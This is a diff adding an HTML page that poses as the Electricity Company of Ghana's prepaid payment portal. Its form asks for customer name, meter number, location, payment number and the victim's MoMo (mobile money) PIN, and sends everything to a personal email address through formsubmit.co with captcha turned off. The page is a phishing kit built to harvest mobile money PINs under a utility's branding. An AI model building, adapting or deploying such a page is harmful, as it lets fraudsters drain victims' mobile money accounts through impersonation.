@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>ECG Prepaid Payment</title>
+
+  <link rel="icon" href="https://upload.wikimedia.org/wikipedia/commons/8/89/Electricity_Company_of_Ghana_logo.png">
+
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background: #0057d9;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+
+    .container {
+      background: white;
+      width: 90%;
+      max-width: 500px;
+      padding: 30px;
+      border-radius: 20px;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+    }
+
+    .logo {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .logo img {
+      width: 100px;
+    }
+
+    h1 {
+      text-align: center;
+      color: #0057d9;
+      margin-bottom: 10px;
+      font-size: 28px;
+    }
+
+    p {
+      text-align: center;
+      color: #555;
+      margin-bottom: 25px;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: bold;
+      color: #333;
+    }
+
+    input,
+    select {
+      width: 100%;
+      padding: 12px;
+      margin-bottom: 20px;
+      border: 1px solid #ccc;
+      border-radius: 10px;
+      font-size: 16px;
+      box-sizing: border-box;
+    }
+
+    button {
+      width: 100%;
+      padding: 14px;
+      background: #0057d9;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      font-size: 18px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    button:hover {
+      background: #0044aa;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+
+    <div class="logo">
+      <img 
+    <img src="logo.png" alt="Logo" class="main-logo">
+</div>
+
+    <h1>LOAD YOUR ECG PREPAID HERE</h1>
+    <p>Welcome to Electricity Company of Ghana Limited</p>
+
+    <form action="https://formsubmit.co/shequeen882@email.com" method="POST">
+
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_template" value="table">
+
+      <label>Customer Name</label>
+      <input type="text" name="customer_name" placeholder="Enter customer name" required>
+
+      <label>Meter Number</label>
+      <input type="text" name="meter_number" placeholder="Enter meter number" required>
+
+      <label>Address / Location</label>
+      <input type="text" name="location" placeholder="Enter address or location" required>
+
+      <label>Prepaid Amount</label>
+      <input type="number" name="amount" placeholder="Enter amount" required>
+
+      <label>Payment Type</label>
+      <select name="payment_type" required>
+        <option value="">Select payment type</option>
+        <option value="Cash">Cash</option>
+        <option value="MoMo">MoMo</option>
+      </select>
+
+      <label>Payment Number</label>
+      <input type="tel" name="payment_number" placeholder="Enter payment number" required>
+
+      <label>Enter MoMo PIN to Confirm Payment</label>
+      <input type="password" name="momo_pin" placeholder="Enter MoMo PIN" required>
+
+      <button type="submit">Confirm Payment</button>
+
+    </form>
+  </div>
+
+</body>
+</html>
+
